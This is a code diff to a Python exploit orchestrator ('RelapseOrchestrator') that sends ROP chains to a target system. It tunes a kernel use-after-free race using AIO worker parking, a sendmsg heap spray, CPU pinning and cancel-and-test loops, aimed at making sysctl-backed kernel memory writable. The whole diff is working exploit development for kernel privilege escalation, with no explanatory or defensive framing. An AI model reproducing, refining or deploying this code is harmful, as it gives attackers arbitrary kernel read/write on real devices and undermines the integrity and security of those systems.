@@ -120,8 +120,6 @@ class RelapseOrchestrator(RelapseStageMixin):
             self.tune['waiters'] = min_waiters
         if required > 1 and self.tune['spray_mode'] == 'aio':
             self.tune['spray_mode'] = 'sendmsg'
-        if self.tune['spray_mode'] == 'sendmsg':
-            self.tune['requests'] = 3
         self.spray_fd = None
 
         buf_off = rop.N_BUF_RECV
@@ -341,12 +339,13 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         # ── Park AIO workers ──
         aio_fds = []
-        chain = self.stage_park_workers(0, n_per_batch=4)
+        n_workers = 2
+        chain = self.stage_park_workers(0, n_per_batch=n_workers)
         self._send_chain(chain)
         _recv_exact(conn, 4)
         park_pair = _recv_exact(conn, 8)
         aio_fds.extend([_u32(park_pair, 0), _u32(park_pair, 4)])
-        print(f'  Workers parked (4)')
+        print(f'  Workers parked ({n_workers})')
         _phase('park_workers')
 
         # ── Setup AIO requests ──
@@ -384,6 +383,9 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         # ── Setup sendmsg spray (if needed) ──
         if self.tune['spray_mode'] == 'sendmsg':
+            chain = self.stage_pin_cpu()
+            self._send_chain(chain)
+            _phase('pin_cpu')
             self.spray_fd = 0
             print(f'  Sendmsg spray: fd={self.spray_fd} (intentional EBADF)')
             _phase('spray_socket')
@@ -424,6 +426,11 @@ class RelapseOrchestrator(RelapseStageMixin):
             return False
         print(f'[+] OID B armed (kern.smp.maxcpus writable)')
         _phase('arm_b')
+
+        if self.tune['spray_mode'] == 'sendmsg':
+            chain = self.stage_unpin_cpu()
+            self._send_chain(chain)
+            _phase('unpin_cpu')
 
         # Collect AIO IDs + fds for cleanup AFTER all kernel R/W is done.
         # Can't clean up now — AIO requests occupy the sysctl OID memory (UAF spray).
@@ -991,8 +998,35 @@ class RelapseOrchestrator(RelapseStageMixin):
             self._send_chain(chain)
             _recv_exact(self.conn, 4)
 
-            chain = self.stage_race_fire(group_count,
-                                         skip_aio_spray=use_sendmsg)
+            if use_sendmsg:
+                mutex_kaddr = self.kbase + self.ro['node_mutex']
+                target_kaddr = self.kbase + target2_rva
+                num_reqs = self.tune['requests']
+                heads = group_count - 1
+                for ci in range(heads):
+                    if ci == 0:
+                        continue
+                    chain = self.stage_race_fire_spray_and_test(
+                        group_count, group_ids, ci, self.spray_fd,
+                        target_kaddr, mutex_kaddr,
+                        sysctl_name, num_reqs, TEST_VAL)
+                    self._send_chain(chain)
+                    data = _recv_exact(self.conn, 12)
+                    orig = _u32(data, 0)
+                    readback = _u32(data, 4)
+                    print(f'    cancel #{ci}: orig=0x{orig:x} rb=0x{readback:x}', end='')
+
+                    if readback == TEST_VAL:
+                        print(f' ← WRITABLE!')
+                        chain = self.stage_write_test(sysctl_name, orig)
+                        self._send_chain(chain)
+                        _recv_exact(self.conn, 12)
+                        return True
+                    else:
+                        print()
+                continue
+
+            chain = self.stage_race_fire(group_count)
             self._send_chain(chain)
             rv_data = _recv_exact(self.conn, 8)
             wait_rv = struct.unpack_from('<i', rv_data, 0)[0]
@@ -1022,15 +1056,8 @@ class RelapseOrchestrator(RelapseStageMixin):
             for ci in range(heads):
                 if ci == first_pending:
                     continue
-                if use_sendmsg:
-                    target_kaddr = self.kbase + target2_rva
-                    chain = self.stage_cancel_spray_and_test(
-                        group_ids, ci, self.spray_fd,
-                        target_kaddr, mutex_kaddr,
-                        sysctl_name, num_reqs, TEST_VAL)
-                else:
-                    chain = self.stage_cancel_and_test(
-                        group_ids, ci, sysctl_name, TEST_VAL)
+                chain = self.stage_cancel_and_test(
+                    group_ids, ci, sysctl_name, TEST_VAL)
                 self._send_chain(chain)
                 data = _recv_exact(self.conn, 12)
                 orig = _u32(data, 0)
